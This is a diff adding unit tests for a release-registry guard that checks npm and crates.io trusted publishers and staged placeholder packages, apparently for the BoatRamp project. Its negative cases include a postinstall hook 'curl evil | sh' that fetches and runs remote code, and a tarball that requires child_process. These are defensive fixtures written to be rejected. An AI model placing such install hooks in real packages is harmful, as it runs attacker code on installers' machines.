@@ -1,6 +1,7 @@
 // Unit tests for the release registry guard's decisions (`node --test scripts/release-registry-guard.test.mjs`).
 import { test } from "node:test";
 import assert from "node:assert/strict";
+import { gzipSync } from "node:zlib";
 import {
   DEFAULT_NPM_PUBLISHERS,
   DEFAULT_PROVENANCE,
@@ -15,6 +16,11 @@ import {
   preflightNpm,
   scopePackages,
   sha256Hex,
+  requireExistingCrate,
+  trustedPublisherProblem,
+  stagePlaceholderProblem,
+  stagePlaceholderTarballProblem,
+  STAGE_PLACEHOLDER_DESCRIPTION,
 } from "./release-registry-guard.mjs";
 
 const expected = ["giacomocariello"];
@@ -218,4 +224,131 @@ test("the default npm identities accept the published maintainer and still refus
   assert.equal(preflightNpm({ name: "@boatramp/sdk", status: 200, packument: real, expected: DEFAULT_NPM_PUBLISHERS }).action, "ok");
   const coMaintained = packument("boatramp", integrity, ["boatramp", "someone-else"]);
   assert.equal(preflightNpm({ name: "@boatramp/sdk", status: 200, packument: coMaintained, expected: DEFAULT_NPM_PUBLISHERS }).action, "fail");
+});
+
+// ---- Trusted Publishing (crates.io) --------------------------------------------------------------
+
+const viaTrustpub = (repository, provider = "github") => ({
+  version: { checksum: sum, published_by: null, trustpub_data: { provider, repository, run_id: "1", sha: "abc" } },
+});
+
+test("crates.io: our identical version published by THIS repo's trusted publisher is skipped", () => {
+  const d = crate({ ownersStatus: 200, ownersJson: ours, versionStatus: 200, versionJson: viaTrustpub("BoatRamp/BoatRamp") });
+  assert.equal(d.action, "skip");
+  assert.match(d.reason, /trusted publishing/);
+});
+
+test("crates.io: a trusted-publishing upload from any other repository or provider FAILS", () => {
+  for (const vj of [viaTrustpub("squatter/BoatRamp"), viaTrustpub("BoatRamp/BoatRamp", "gitlab"), viaTrustpub(undefined)]) {
+    const d = crate({ ownersStatus: 200, ownersJson: ours, versionStatus: 200, versionJson: vj });
+    assert.equal(d.action, "fail");
+    assert.match(d.reason, /trusted publisher/);
+  }
+  // Different bytes still fail even from our trusted publisher.
+  const other = viaTrustpub("BoatRamp/BoatRamp");
+  other.version.checksum = "00";
+  assert.equal(crate({ ownersStatus: 200, ownersJson: ours, versionStatus: 200, versionJson: other }).action, "fail");
+});
+
+test("crates.io: the trusted-publishing release path refuses a crate that does not exist yet", () => {
+  const d = requireExistingCrate({ name: "boatramp-new", ownersStatus: 404 });
+  assert.equal(d.action, "fail");
+  assert.match(d.reason, /cannot create a crate/);
+  assert.equal(requireExistingCrate({ name: "boatramp", ownersStatus: 200 }).action, "ok");
+});
+
+// ---- Trusted Publishing (npm) --------------------------------------------------------------------
+
+test("npm: a GitHub trusted publisher is accepted, any other provider refused", async () => {
+  const tp = (id) => ({ name: "GitHub Actions", email: "npm-oidc-no-reply@github.com", trustedPublisher: { id, oidcConfigId: "x" } });
+  assert.equal(trustedPublisherProblem({ _npmUser: tp("github") }), undefined);
+  assert.equal(trustedPublisherProblem({ _npmUser: { name: "boatramp" } }), undefined);
+  assert.match(trustedPublisherProblem({ _npmUser: tp("gitlab") }), /not GitHub Actions/);
+  // End to end: a trusted-published version (published as "GitHub Actions") with our provenance skips;
+  // the same with a GitLab trusted publisher fails.
+  const pk = packument("GitHub Actions", integrity);
+  pk.versions["0.78.0"]._npmUser = tp("github");
+  assert.equal((await npm({ status: 200, packument: pk })).action, "skip");
+  pk.versions["0.78.0"]._npmUser = tp("gitlab");
+  assert.equal((await npm({ status: 200, packument: pk })).action, "fail");
+});
+
+// ---- npm staged-publishing placeholder -----------------------------------------------------------
+
+/** A minimal ustar + gzip archive of `files` ({ path: content }). */
+function makeTgz(files) {
+  const blocks = [];
+  for (const [path, content] of Object.entries(files)) {
+    const data = Buffer.from(content);
+    const h = Buffer.alloc(512);
+    h.write(path, 0, "utf8");
+    h.write("0000644\0", 100);
+    h.write("0000000\0", 108);
+    h.write("0000000\0", 116);
+    h.write(data.length.toString(8).padStart(11, "0") + "\0", 124);
+    h.write("00000000000\0", 136);
+    h.write("        ", 148);
+    h.write("0", 156);
+    h.write("ustar\0", 257);
+    h.write("00", 263);
+    let sum = 0;
+    for (const b of h) sum += b;
+    h.write(sum.toString(8).padStart(6, "0") + "\0 ", 148);
+    blocks.push(h, data, Buffer.alloc((512 - (data.length % 512)) % 512));
+  }
+  blocks.push(Buffer.alloc(1024));
+  return gzipSync(Buffer.concat(blocks));
+}
+
+const PKG = "@boatramp/sdk";
+const stubJson = JSON.stringify({ name: PKG, version: "0.0.0-stage", stub: true, description: STAGE_PLACEHOLDER_DESCRIPTION });
+const stubTgz = makeTgz({ "package/package.json": stubJson, "package/README.md": "# Temporary Holding Version\n" });
+/** The placeholder manifest exactly as npm serves it (shape observed on real placeholders). */
+const stubManifest = (over = {}) => ({
+  name: PKG,
+  version: "0.0.0-stage",
+  _id: `${PKG}@0.0.0-stage`,
+  stub: true,
+  maintainers: [{ name: "boatramp", email: "staff@boatramp.cloud" }],
+  dist: { shasum: "x", tarball: "https://registry.npmjs.org/@boatramp/sdk/-/sdk-0.0.0-stage.tgz", fileCount: 2, integrity: npmIntegrity(stubTgz), unpackedSize: 331 },
+  _npmUser: { name: "boatramp", email: "staff@boatramp.cloud" },
+  description: STAGE_PLACEHOLDER_DESCRIPTION,
+  directories: {},
+  ...over,
+});
+const placeholder = (o) => stagePlaceholderProblem({ name: PKG, version: "0.0.0-stage", manifest: stubManifest(), expected: DEFAULT_NPM_PUBLISHERS, ...o });
+
+test("npm: our staged-publishing placeholder is benign (manifest and tarball)", () => {
+  assert.equal(placeholder(), undefined);
+  // Staged through Trusted Publishing, the placeholder's publisher is GitHub Actions.
+  assert.equal(placeholder({ manifest: stubManifest({ _npmUser: { name: "GitHub Actions", trustedPublisher: { id: "github" } } }) }), undefined);
+  assert.equal(stagePlaceholderTarballProblem({ name: PKG, tgz: stubTgz, integrity: npmIntegrity(stubTgz) }), undefined);
+});
+
+test("npm: anything but the exact placeholder is NOT treated as benign", () => {
+  for (const [why, o] of [
+    ["another version", { version: "0.0.1-stage" }],
+    ["another package's manifest", { manifest: stubManifest({ name: "@boatramp/evil" }) }],
+    ["not a stub", { manifest: stubManifest({ stub: false }) }],
+    ["another description", { manifest: stubManifest({ description: "real code" }) }],
+    ["install scripts", { manifest: stubManifest({ scripts: { postinstall: "curl evil | sh" } }) }],
+    ["a bin", { manifest: stubManifest({ bin: { x: "x.js" } }) }],
+    ["dependencies", { manifest: stubManifest({ dependencies: { evil: "1" } }) }],
+    ["a big tarball", { manifest: stubManifest({ dist: { ...stubManifest().dist, fileCount: 40, unpackedSize: 900000 } }) }],
+    ["a foreign publisher", { manifest: stubManifest({ _npmUser: { name: "squatter" } }) }],
+    ["a GitLab trusted publisher", { manifest: stubManifest({ _npmUser: { name: "GitLab", trustedPublisher: { id: "gitlab" } } }) }],
+  ]) {
+    assert.notEqual(placeholder(o), undefined, why);
+  }
+});
+
+test("npm: a placeholder tarball carrying code or other bytes is NOT benign", () => {
+  const withCode = makeTgz({ "package/package.json": stubJson, "package/index.js": "require('child_process')" });
+  const extraKey = makeTgz({ "package/package.json": JSON.stringify({ ...JSON.parse(stubJson), scripts: { preinstall: "x" } }) });
+  const otherName = makeTgz({ "package/package.json": JSON.stringify({ ...JSON.parse(stubJson), name: "@boatramp/evil" }) });
+  for (const [why, bytes] of [["a code file", withCode], ["install scripts", extraKey], ["another name", otherName]]) {
+    assert.notEqual(stagePlaceholderTarballProblem({ name: PKG, tgz: bytes, integrity: npmIntegrity(bytes) }), undefined, why);
+  }
+  // Bytes that do not match the manifest's integrity.
+  assert.match(stagePlaceholderTarballProblem({ name: PKG, tgz: withCode, integrity: npmIntegrity(stubTgz) }), /integrity/);
 });
